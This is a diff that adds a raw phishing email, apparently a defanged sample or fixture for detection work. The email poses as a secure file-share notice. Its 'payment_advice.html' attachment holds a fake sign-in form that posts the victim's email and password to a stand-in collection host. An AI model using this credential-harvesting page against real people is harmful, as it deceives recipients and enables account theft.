@@ -1,0 +1,37 @@
+Return-Path: <secure-docs@file-share.example>
+Received: from smtp.file-share.example (smtp.file-share.example [91.219.236.14])
+ by mx.northwind-traders.example (Postfix) with ESMTPS id 7Bc1
+ for <priya.sharma@northwind-traders.example>; Mon, 30 Nov 2026 17:41:19 +0530
+Authentication-Results: mx.northwind-traders.example;
+ spf=pass smtp.mailfrom=file-share.example;
+ dkim=none (message not signed) header.d=none;
+ dmarc=none (no DMARC record found) header.from=file-share.example
+From: "Secure File Share" <secure-docs@file-share.example>
+Reply-To: "Secure File Share" <secure-docs@file-share.example>
+To: priya.sharma@northwind-traders.example
+Subject: You have received a secure document (1 new file)
+Date: Mon, 30 Nov 2026 17:41:15 +0530
+Message-ID: <7Bc1@file-share.example>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="b3_fs"
+
+--b3_fs
+Content-Type: text/plain; charset="utf-8"
+
+You have received a secure document. Please open the attached file to view it.
+
+--b3_fs
+Content-Type: text/html; charset="utf-8"; name="payment_advice.html"
+Content-Disposition: attachment; filename="payment_advice.html"
+Content-Transfer-Encoding: 7bit
+
+<html><body>
+<h2>Secure Document</h2>
+<form action="hxxps://file-share[.]example/collect" method="post">
+<p>Sign in to view your document</p>
+<input name="email" placeholder="Email address">
+<input name="password" type="password" placeholder="Password">
+<button type="submit">Open Document</button>
+</form>
+</body></html>
+--b3_fs--
